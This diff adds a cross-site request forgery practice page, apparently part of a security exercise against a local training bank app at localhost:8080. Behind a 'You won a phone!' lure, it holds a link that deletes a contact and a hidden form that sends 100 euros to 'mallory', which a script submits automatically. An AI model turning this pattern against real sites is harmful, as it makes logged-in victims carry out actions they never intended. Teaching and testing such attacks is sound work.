@@ -1,0 +1,23 @@
+<!DOCTYPE html>
+<!-- D7, part 1: a trap for somebody who is logged in to the bank in vulnerable.py.
+     Only for this practice app: every address in here has to start with http://localhost:8080 -->
+<html>
+<head><title>Win a phone!</title></head>
+<body>
+<h1>You won a phone!</h1>
+
+<!-- 1. A link. Whoever clicks it, deletes the contact ada at the bank without knowing. -->
+<p><a href="http://localhost:8080/contact/delete?name=ada">Show me the phone</a></p>
+
+<!-- 2. A form with hidden fields, that sends 100 euros to mallory. -->
+<form method="post" action="http://localhost:8080/transfer">
+  <input type="hidden" name="to" value="mallory">
+  <input type="hidden" name="amount" value="100">
+</form>
+
+<!-- This sends the first form of the page after 5 seconds, without a click. It's finished. -->
+<script>
+  setTimeout(function () { document.forms[0].submit(); }, 5000);
+</script>
+</body>
+</html>
